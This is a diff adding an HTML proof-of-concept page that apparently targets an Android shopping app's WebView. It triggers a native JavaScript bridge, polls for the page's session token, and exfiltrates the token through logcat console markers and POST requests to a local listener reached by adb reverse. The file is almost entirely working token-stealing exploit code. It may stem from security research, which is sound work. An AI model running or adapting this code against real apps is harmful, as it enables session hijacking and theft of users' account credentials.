@@ -1,0 +1,25 @@
+<!doctype html>
+<html><head><meta name="viewport" content="width=device-width,initial-scale=1"><title>PoC reveal (samarl3)</title>
+<style>body{font:13px monospace;padding:12px}textarea{width:100%;height:260px}</style></head>
+<body>
+<h3 id="s">waiting for token…</h3>
+<p>Select-all + copy the box below if needed.</p>
+<textarea id="t" readonly></textarea>
+<script>
+function got(tok){
+  document.getElementById('s').textContent = 'TOKEN len=' + tok.length;
+  var ta = document.getElementById('t'); ta.value = tok;
+  try { ta.focus(); ta.select(); ta.setSelectionRange(0, tok.length); } catch(e){}
+  // channel 1: WebView console -> logcat
+  try { console.log('VIPTOKDUMP_START' + tok + 'VIPTOKDUMP_END'); } catch(e){}
+  // channel 2: localhost listener via adb reverse (works only if cleartext-to-localhost allowed)
+  try { fetch('http://127.0.0.1:8099/t', {method:'POST', body: tok}); } catch(e){}
+  try { var x = new XMLHttpRequest(); x.open('POST','http://127.0.0.1:8099/t', true); x.send(tok); } catch(e){}
+}
+try { window.MoaWebTokenJsBridge.onClientReady('VIP_SHOP_PAGE_READY_ACK'); } catch(e){}
+var n = 0, iv = setInterval(function(){
+  n++; var tok = window.vipshop && window.vipshop.token;
+  if (tok) { clearInterval(iv); got(String(tok)); }
+  else if (n > 30) { clearInterval(iv); document.getElementById('s').textContent = 'no token after 15s'; }
+}, 500);
+</script></body></html>
